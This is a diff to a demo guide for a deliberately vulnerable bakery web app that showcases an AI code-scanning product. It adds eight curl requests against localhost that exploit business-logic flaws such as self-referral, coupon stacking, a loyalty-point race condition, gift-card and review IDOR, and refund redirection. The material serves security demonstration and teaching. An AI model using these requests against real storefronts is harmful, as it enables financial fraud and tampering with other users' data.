@@ -35,6 +35,7 @@ This guide walks through every live-exploitable vulnerability in the demo app, e
    - [Artifact Signing & Supply Chain Integrity](#artifact-signing--supply-chain-integrity)
    - [AI Governance](#ai-governance)
    - [License Compliance](#license-compliance)
+   - [Advanced Business Logic Detection](#advanced-business-logic-detection-ai-sast-differentiator)
 4. [Demo Flow Cheat Sheet](#demo-flow-cheat-sheet)
 
 ---
@@ -710,6 +711,103 @@ The `transaction_ref` is concatenated into a shell command, giving the attacker 
 - `highcharts@9.0.0` — CC BY-NC 3.0 (non-commercial only!) used in a commercial bakery
 - `ag-grid-enterprise@27.0.0` — requires paid commercial license
 
+### Advanced Business Logic Detection (AI SAST Differentiator)
+
+**Key Demo Story:** "Beyond traditional SAST and basic business logic, AI SAST detects advanced financial fraud patterns, race conditions, and access control gaps across the loyalty, ordering, referral, and review subsystems. These 14 findings are impossible for rule-based tools to detect."
+
+**Where to look:**
+- `service/BusinessLogicService.java` — 11 vulnerable methods covering loyalty manipulation, coupon abuse, refund fraud, review tampering, and tier exploitation
+- `controller/BusinessLogicController.java` — REST controller exposing all endpoints
+- `service/OrderService.java` → `applyPromo()` — promo code reuse (no use-count decrement)
+- `controller/OrderController.java` → `createOrder()` / `createCustomOrder()` — negative quantity and price override
+
+**Example exploit demos:**
+
+**1. Self-Referral Bonus Abuse:**
+```bash
+# User refers themselves — no check that referrer != referee
+curl -X POST "http://localhost:8080/api/referral" \
+  -H "Content-Type: application/json" \
+  -d '{"referrerId": 3, "friendEmail": "sweetfan42@baileybakery.com"}'
+# Result: User #3 gets referral bonus points for "referring" themselves
+```
+
+**2. Coupon Stacking / Compounding Discounts:**
+```bash
+# Apply multiple promo codes to the same order — each compounds the discount
+curl -X POST "http://localhost:8080/api/orders/1/promos" \
+  -H "Content-Type: application/json" \
+  -d '{"promoCodes": ["WELCOME10", "HOLIDAY25", "WELCOME10"]}'
+# Result: 10% off, then 25% off the discounted price, then 10% again
+# $100 -> $90 -> $67.50 -> $60.75 (should reject duplicate + stacking)
+```
+
+**3. Race Condition — Loyalty Point Redemption:**
+```bash
+# Send concurrent redemption requests to overdraw loyalty balance
+# User has 250 points, tries to redeem 200 twice simultaneously
+curl -X POST "http://localhost:8080/api/loyalty/redeem" \
+  -H "Content-Type: application/json" \
+  -d '{"userId": 3, "points": 200}' &
+curl -X POST "http://localhost:8080/api/loyalty/redeem" \
+  -H "Content-Type: application/json" \
+  -d '{"userId": 3, "points": 200}' &
+wait
+# Result: Both succeed — 400 points redeemed from a 250-point balance (TOCTOU race)
+```
+
+**4. Gift Card Transfer IDOR:**
+```bash
+# Transfer someone else's gift card without proving ownership
+curl -X POST "http://localhost:8080/api/loyalty/transfer" \
+  -H "Content-Type: application/json" \
+  -d '{"giftCardId": 42, "toUserId": 3}'
+# Result: Gift card #42 (owned by another user) transferred to attacker
+```
+
+**5. Expired Promo Code Acceptance:**
+```bash
+# Apply an expired promo code — expiration date is never checked
+curl -X POST "http://localhost:8080/api/promo/validate" \
+  -H "Content-Type: application/json" \
+  -d '{"code": "SUMMER2024", "orderId": 1}'
+# Result: Expired code accepted and discount applied
+```
+
+**6. Refund to Different Payment Method:**
+```bash
+# Original order paid by credit card, refund directed to a different account
+curl -X POST "http://localhost:8080/api/orders/1/refund" \
+  -H "Content-Type: application/json" \
+  -d '{"refundMethod": "gift_card", "refundAccountId": "attacker-gc-999"}'
+# Result: Refund goes to attacker's gift card instead of original payment method
+```
+
+**7. Review Manipulation (IDOR):**
+```bash
+# Edit someone else's review without ownership check
+curl -X PUT "http://localhost:8080/api/reviews/1/edit" \
+  -H "Content-Type: application/json" \
+  -d '{"rating": 1, "content": "Terrible! Never buy from here."}'
+# Result: Review #1 (written by another user) modified by attacker
+```
+
+**8. Bulk Order Discount Bypass:**
+```bash
+# Place a "bulk" order that should qualify for volume discount
+# but the per-item calculation doesn't aggregate correctly
+curl -X POST "http://localhost:8080/api/orders/bulk" \
+  -H "Content-Type: application/json" \
+  -d '{"items": [{"recipeId": 1, "quantity": 1}, {"recipeId": 1, "quantity": 1}, {"recipeId": 1, "quantity": 1}]}'
+# Result: 3 separate line items of qty 1 — none qualifies for bulk discount
+# vs. a single line of qty 3 that would. Splitting bypasses threshold.
+```
+
+**Talking points:**
+- "These are real financial fraud patterns that cost e-commerce companies millions. The code is syntactically valid — it does math, queries databases, and returns responses. The vulnerabilities are in what the code *doesn't* check."
+- "Rule-based tools cannot detect these because there's no dangerous function call, no tainted data flow to a sink. The flaw is the *absence* of a business rule: 'you can't refer yourself,' 'you can't stack coupons,' 'you can't redeem more points than you have.'"
+- "AI SAST understands the business semantics: loyalty points are a finite resource, promo codes have usage limits, refunds should go back to the original payment method, and reviews belong to their authors."
+
 ---
 
 ## Demo Flow Cheat Sheet
@@ -729,12 +827,13 @@ The `transaction_ref` is concatenated into a shell command, giving the attacker 
 1. **App walkthrough** (5 min) — browse menu, order, reviews, show it's realistic
 2. **Exploit panel — SAST findings** (10 min) — SQL injection, XSS, path traversal, command injection, SSTI
 3. **Exploit panel — Business logic** (10 min) — IDOR, mass assignment, negative quantity, promo stacking, price manipulation
-4. **Exploit panel — Other categories** (5 min) — secrets, weak tokens, open redirect, missing auth
-5. **Toggle all to Fixed** (2 min) — show every exploit blocked
-6. **Cross-repo SAST** (5 min) — show how PlatformController → PlatformService → bailey-bakery-common creates 10 cross-repo vulns that single-repo scanners miss
-7. **Endor Labs scan walkthrough** (8 min) — SCA reachability, AI SAST findings vs Semgrep, secrets, containers, CI/CD, AI governance, licenses
-8. **Artifact signing** (3 min) — trigger `sign-artifacts.yml`, show build-sign-verify pipeline, show signed artifacts in Endor Labs UI with provenance
-9. **Policy enforcement** (3 min) — show how findings can be enforced as CI/CD gates
+4. **Advanced business logic** (5 min) — self-referral, coupon stacking, loyalty race condition, refund fraud, review IDOR, expired promos (use curl demos from the Advanced Business Logic section above)
+5. **Exploit panel — Other categories** (5 min) — secrets, weak tokens, open redirect, missing auth
+6. **Toggle all to Fixed** (2 min) — show every exploit blocked
+7. **Cross-repo SAST** (5 min) — show how PlatformController → PlatformService → bailey-bakery-common creates 10 cross-repo vulns that single-repo scanners miss
+8. **Endor Labs scan walkthrough** (8 min) — SCA reachability, AI SAST findings vs Semgrep, secrets, containers, CI/CD, AI governance, licenses
+9. **Artifact signing** (3 min) — trigger `sign-artifacts.yml`, show build-sign-verify pipeline, show signed artifacts in Endor Labs UI with provenance
+10. **Policy enforcement** (3 min) — show how findings can be enforced as CI/CD gates
 
 ### Key Talking Points Per Audience
 
